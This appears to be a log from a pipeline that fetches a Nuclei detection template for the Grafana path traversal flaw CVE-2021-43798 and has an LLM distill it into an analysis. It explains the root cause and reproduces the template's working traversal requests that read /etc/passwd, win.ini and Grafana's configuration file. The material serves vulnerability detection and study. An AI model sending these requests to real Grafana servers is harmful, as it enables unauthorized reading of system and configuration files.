@@ -1,0 +1,50 @@
+2026-08-07 15:33:17,508 - INFO     - Fetching content from URL using undetected-chromedriver: https://raw.githubusercontent.com/projectdiscovery/nuclei-templates/a5032b272e65250faf1161d46484fb9610fe89d9/http/cves/2021/CVE-2021-43798.yaml...
+2026-08-07 15:33:31,404 - INFO     - Found CVE ID(s): CVE-2021-43798
+2026-08-07 15:33:31,627 - INFO     - Requesting LLM to distill thought-template...
+2026-08-07 15:33:35,235 - INFO     - Distilled thought-template:
+### Vulnerability Class: Path Traversal (Arbitrary File Read) in Grafana 8.0.0-beta1 through 8.3.0 (CVE-2021-43798, CWE-22)
+
+**Core Principle / Root Cause**: The vulnerability stems from flawed path normalization and a lack of proper input validation in the handling of static plugin assets. Specifically, the application fails to adequately sanitize user-supplied path components following the `/public/plugins/` endpoint, allowing directory traversal sequences (e.g., `../`) to escape the intended web root and access arbitrary files on the underlying filesystem.
+
+**Attack Pattern / Methodology**:
+- **HTTP Endpoint**: The vulnerable functionality is exposed via the web route handling static files for installed plugins, structured as `<grafana_host_url>/public/plugins/NAME/` where `NAME` corresponds to any valid installed plugin ID (e.g., `alertlist`).
+- **Payload Structure**: Attackers leverage directory traversal sequences (`../`) appended immediately after the valid plugin endpoint to move backward through the directory hierarchy before requesting sensitive system files.
+- **Traversal Depth**: A sufficient number of directory traversal steps (typically 10 to 20 levels) are chained together to ensure the path escapes the application directory and reaches the root filesystem (`/etc/passwd`, `windows/win.ini`, or configuration files like `conf/defaults.ini`).
+
+**Detection / Verification Strategy**:
+- Send an HTTP `GET` request targeting the `/public/plugins/{plugin_id}/` endpoint chained with multiple directory traversal sequences followed by a known sensitive file path.
+- Verify the vulnerability based on the presence of an HTTP `200 OK` status code, a `text/plain` content header, and regex matches corresponding to expected file contents (e.g., `root:.*:0:([0-9]+):` for `/etc/passwd` or `[fonts]` sections for `win.ini`).
+
+**Concrete Example Analysis**:
+The provided source text contains a Nuclei YAML template detailing the exact HTTP requests and matching logic used to discover this vulnerability:
+
+```yaml
+http:
+  - method: GET
+    path:
+      - '{{BaseURL}}/public/plugins/alertlist/../../../../../../../../../../../../../../../../../../../etc/passwd'
+      - '{{BaseURL}}/public/plugins/alertlist/../../../../../../../../../../../../../../../../../../../windows/win.ini'
+      - '{{BaseURL}}/public/plugins/alertlist/../../../../../conf/defaults.ini'
+
+    stop-at-first-match: true
+
+    matchers-condition: and
+    matchers:
+      - type: word
+        part: header
+        words:
+          - "text/plain"
+
+      - type: regex
+        regex:
+          - 'root:.*:0:([0-9]+):'
+          - '\/tmp\/grafana\.sock'
+          - '\[(fonts|extensions|Mail|files)\]'
+        condition: or
+
+      - type: status
+        status:
+          - 200
+```
+
+- **Why it works**: The request accesses the installed `alertlist` plugin endpoint (`/public/plugins/alertlist/`), which the application resolves by looking into the plugin's directory on disk. By injecting multiple `../` sequences, the application's path resolution logic fails to restrict the path to the plugin folder, allowing traversal outside of the intended root directory to read sensitive OS or configuration files like `/etc/passwd` or `conf/defaults.ini`.
